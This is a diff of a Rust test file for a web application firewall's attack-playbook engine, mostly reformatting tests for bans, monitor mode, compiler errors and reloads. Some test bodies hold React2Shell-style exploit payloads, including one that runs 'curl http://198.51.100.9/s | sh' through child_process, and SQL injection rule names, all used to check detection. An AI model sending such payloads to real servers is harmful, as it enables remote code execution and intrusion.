@@ -7,7 +7,10 @@ use super::*;
 const MINUTE: i64 = 60_000;
 
 fn build(source: &str) -> Arc<Runtime> {
-    Runtime::new(compile(source, None).expect("script compiles"), Limits::default())
+    Runtime::new(
+        compile(source, None).expect("script compiles"),
+        Limits::default(),
+    )
 }
 
 fn info(ip: &str, method: &str, uri: &str, headers: &[(&str, &str)]) -> RequestInfo {
@@ -27,7 +30,9 @@ fn info(ip: &str, method: &str, uri: &str, headers: &[(&str, &str)]) -> RequestI
 }
 
 fn error(source: &str) -> String {
-    compile(source, None).expect_err("script is rejected").to_string()
+    compile(source, None)
+        .expect_err("script is rejected")
+        .to_string()
 }
 
 const BASIC: &str = r#"
@@ -80,7 +85,9 @@ fn visitors_do_not_share_progress() {
 #[test]
 fn escalation_blocks_the_visitor_afterwards() {
     let runtime = build(BASIC);
-    runtime.session(info("10.0.0.5", "GET", "/a", &[])).head_at(0);
+    runtime
+        .session(info("10.0.0.5", "GET", "/a", &[]))
+        .head_at(0);
     let hit = runtime
         .session(info("10.0.0.5", "GET", "/b", &[]))
         .head_at(1000);
@@ -100,19 +107,29 @@ fn escalation_blocks_the_visitor_afterwards() {
 #[test]
 fn an_operator_can_lift_a_ban() {
     let runtime = build(BASIC);
-    runtime.session(info("10.0.0.50", "GET", "/a", &[])).head_at(0);
-    runtime.session(info("10.0.0.50", "GET", "/b", &[])).head_at(1000);
-    let banned = runtime.session(info("10.0.0.50", "GET", "/", &[])).head_at(2000);
+    runtime
+        .session(info("10.0.0.50", "GET", "/a", &[]))
+        .head_at(0);
+    runtime
+        .session(info("10.0.0.50", "GET", "/b", &[]))
+        .head_at(1000);
+    let banned = runtime
+        .session(info("10.0.0.50", "GET", "/", &[]))
+        .head_at(2000);
     assert!(banned.enforced().is_some());
     assert_eq!(runtime.unban("10.0.0.50".parse().unwrap()), 1);
-    let free = runtime.session(info("10.0.0.50", "GET", "/", &[])).head_at(3000);
+    let free = runtime
+        .session(info("10.0.0.50", "GET", "/", &[]))
+        .head_at(3000);
     assert!(free.deny.is_none());
 }
 
 #[test]
 fn monitor_mode_reports_but_never_denies_or_bans() {
     let runtime = build(&BASIC.replace("mode block", "mode monitor"));
-    runtime.session(info("10.0.0.6", "GET", "/a", &[])).head_at(0);
+    runtime
+        .session(info("10.0.0.6", "GET", "/a", &[]))
+        .head_at(0);
     let hit = runtime
         .session(info("10.0.0.6", "GET", "/b", &[]))
         .head_at(1000);
@@ -144,7 +161,10 @@ playbook scan {
             .head_at(at)
     };
     assert!(run("/admin/a", 0).deny.is_none());
-    assert!(run("/admin/a", 1000).deny.is_none(), "same path counts once");
+    assert!(
+        run("/admin/a", 1000).deny.is_none(),
+        "same path counts once"
+    );
     assert!(run("/admin/b", 2000).deny.is_none());
     assert!(run("/admin/c", 3000).deny.is_some());
 
@@ -155,7 +175,10 @@ playbook scan {
     };
     slow("/admin/a", 0);
     slow("/admin/b", 40_000);
-    assert!(slow("/admin/c", 90_000).deny.is_none(), "first hit aged out");
+    assert!(
+        slow("/admin/c", 90_000).deny.is_none(),
+        "first hit aged out"
+    );
 }
 
 #[test]
@@ -211,7 +234,12 @@ playbook r {
     let mut session = runtime.session(info("10.0.1.3", "GET", "/", &[]));
     session.head_at(0);
     assert!(session.rule_at("sqli-union-select", 1).deny.is_none());
-    assert!(session.rule_at("sqli-information-schema", 2).enforced().is_some());
+    assert!(
+        session
+            .rule_at("sqli-information-schema", 2)
+            .enforced()
+            .is_some()
+    );
 }
 
 #[test]
@@ -237,7 +265,9 @@ fn state_is_bounded() {
 #[test]
 fn tracks_expire_with_the_window() {
     let runtime = build(BASIC);
-    runtime.session(info("10.0.2.1", "GET", "/a", &[])).head_at(0);
+    runtime
+        .session(info("10.0.2.1", "GET", "/a", &[]))
+        .head_at(0);
     let outcome = runtime
         .session(info("10.0.2.1", "GET", "/b", &[]))
         .head_at(11 * MINUTE);
@@ -305,14 +335,27 @@ playbook p {
         assert!(outcome.enforced().is_some(), "round {at}");
     }
     let once = build(&source.replace(" repeat", ""));
-    assert!(once.session(info("10.0.3.2", "GET", "/x", &[])).head_at(0).deny.is_some());
-    assert!(once.session(info("10.0.3.2", "GET", "/x", &[])).head_at(1).deny.is_none());
+    assert!(
+        once.session(info("10.0.3.2", "GET", "/x", &[]))
+            .head_at(0)
+            .deny
+            .is_some()
+    );
+    assert!(
+        once.session(info("10.0.3.2", "GET", "/x", &[]))
+            .head_at(1)
+            .deny
+            .is_none()
+    );
 }
 
 #[test]
 fn errors_point_at_the_line() {
     let text = error("playbook p {\n  stage s {\n    when bogus == \"x\"\n  }\n}");
-    assert!(text.starts_with("3:10:") || text.starts_with("3:"), "{text}");
+    assert!(
+        text.starts_with("3:10:") || text.starts_with("3:"),
+        "{text}"
+    );
     assert!(text.contains("unknown field `bogus`"), "{text}");
 }
 
@@ -331,11 +374,26 @@ fn the_compiler_rejects_bad_scripts() {
             "defined earlier",
         ),
         (wrap("stage s { when path ~ \"(\" }"), "does not compile"),
-        (wrap("stage s { when body_len ~ \"x\" }"), "compared with a number"),
-        (wrap("stage s { when body_len contains 1 }"), "only supports"),
-        (wrap("stage s { when path > \"x\" }"), "only apply to `body_len`"),
-        (wrap("mode loud stage s { when path == \"/\" }"), "monitor or block"),
-        (wrap("window 1s stage s { when path == \"/\" }"), "between 10s and 7d"),
+        (
+            wrap("stage s { when body_len ~ \"x\" }"),
+            "compared with a number",
+        ),
+        (
+            wrap("stage s { when body_len contains 1 }"),
+            "only supports",
+        ),
+        (
+            wrap("stage s { when path > \"x\" }"),
+            "only apply to `body_len`",
+        ),
+        (
+            wrap("mode loud stage s { when path == \"/\" }"),
+            "monitor or block",
+        ),
+        (
+            wrap("window 1s stage s { when path == \"/\" }"),
+            "between 10s and 7d",
+        ),
         (
             wrap("stage s { when path == \"/\" times 0 }"),
             "between 1 and 256",
@@ -356,9 +414,18 @@ fn the_compiler_rejects_bad_scripts() {
             wrap("stage s { when ip in [\"nonsense\"] }"),
             "not an IP address",
         ),
-        (wrap("colour red stage s { when path == \"/\" }"), "unknown setting"),
-        ("playbook p { stage s { when path == \"/\" }".to_owned(), "not closed"),
-        (wrap("stage s { when path == \"unterminated }"), "unterminated"),
+        (
+            wrap("colour red stage s { when path == \"/\" }"),
+            "unknown setting",
+        ),
+        (
+            "playbook p { stage s { when path == \"/\" }".to_owned(),
+            "not closed",
+        ),
+        (
+            wrap("stage s { when path == \"unterminated }"),
+            "unterminated",
+        ),
     ] {
         let text = error(&source);
         assert!(text.contains(wanted), "{source:?}: {text}");
@@ -380,7 +447,11 @@ fn unknown_rules_are_reported_when_the_rule_set_is_known() {
 #[test]
 fn comments_strings_and_raw_strings_lex() {
     let source = "# top\nplaybook p { # inline\n  title \"a \\\"quoted\\\" \\x41\"\n  stage s { when path ~ r#\"a\"b\"# do tag \"t\" } }";
-    assert!(compile(source, None).is_ok(), "{:?}", compile(source, None).err());
+    assert!(
+        compile(source, None).is_ok(),
+        "{:?}",
+        compile(source, None).err()
+    );
 }
 
 // --- the shipped React2Shell script --------------------------------------
@@ -466,7 +537,8 @@ fn react2shell_walks_the_full_chain_and_bans_the_address() {
     let mut session = runtime.session(info("203.0.113.4", "POST", "/", &headers));
     session.head_at(0);
     // Marker and primitive without the strongest forgery signature.
-    let body = br#"{"_prefix":"x","a":"$1:constructor:constructor","b":"require('child_process')"}"#;
+    let body =
+        br#"{"_prefix":"x","a":"$1:constructor:constructor","b":"require('child_process')"}"#;
     let outcome = session.body_at(body, 1);
     let stages: Vec<&str> = outcome.events.iter().map(|e| e.stage.as_str()).collect();
     assert!(stages.contains(&"flight_markers"), "{stages:?}");
@@ -502,7 +574,10 @@ fn react2shell_escalates_when_probe_and_markers_meet() {
 #[test]
 fn react2shell_records_the_shell_command_stage() {
     let runtime = react2shell();
-    let headers = [("next-action", "x"), ("content-type", "multipart/form-data")];
+    let headers = [
+        ("next-action", "x"),
+        ("content-type", "multipart/form-data"),
+    ];
     let mut session = runtime.session(info("203.0.113.7", "POST", "/", &headers));
     session.head_at(0);
     let body = br#"{"_prefix":"process.mainModule.require('child_process').execSync('curl http://198.51.100.9/s | sh')"}"#;
@@ -537,7 +612,11 @@ fn load_dir_reads_every_wxs_file_and_reports_the_file() {
     std::fs::write(dir.join("a.wxs"), BASIC).unwrap();
     std::fs::write(dir.join("ignored.txt"), "not a script").unwrap();
     assert_eq!(load_dir(&dir, None).unwrap().playbooks.len(), 1);
-    std::fs::write(dir.join("b.wxs"), "playbook x { stage s { when bogus == \"1\" } }").unwrap();
+    std::fs::write(
+        dir.join("b.wxs"),
+        "playbook x { stage s { when bogus == \"1\" } }",
+    )
+    .unwrap();
     let error = load_dir(&dir, None).unwrap_err().to_string();
     assert!(error.contains("b.wxs"), "{error}");
 }
@@ -547,17 +626,25 @@ fn reload_keeps_progress_while_the_stages_are_unchanged() {
     let dir = scratch("reload");
     std::fs::write(dir.join("a.wxs"), BASIC).unwrap();
     let runtime = Runtime::new(load_dir(&dir, None).unwrap(), Limits::default());
-    runtime.session(info("10.9.0.1", "GET", "/a", &[])).head_at(0);
+    runtime
+        .session(info("10.9.0.1", "GET", "/a", &[]))
+        .head_at(0);
     // A changed score does not change the stages: progress stays.
     std::fs::write(dir.join("a.wxs"), BASIC.replace("score +30", "score +31")).unwrap();
     reload(&dir, &runtime, None).unwrap();
-    let hit = runtime.session(info("10.9.0.1", "GET", "/b", &[])).head_at(1000);
+    let hit = runtime
+        .session(info("10.9.0.1", "GET", "/b", &[]))
+        .head_at(1000);
     assert!(hit.enforced().is_some(), "progress survived the reload");
     // A new stage name is a different attack: progress is dropped.
-    runtime.session(info("10.9.0.2", "GET", "/a", &[])).head_at(0);
+    runtime
+        .session(info("10.9.0.2", "GET", "/a", &[]))
+        .head_at(0);
     std::fs::write(dir.join("a.wxs"), BASIC.replace("stage b", "stage c")).unwrap();
     reload(&dir, &runtime, None).unwrap();
-    let fresh = runtime.session(info("10.9.0.2", "GET", "/b", &[])).head_at(1000);
+    let fresh = runtime
+        .session(info("10.9.0.2", "GET", "/b", &[]))
+        .head_at(1000);
     assert!(fresh.deny.is_none());
 }
 
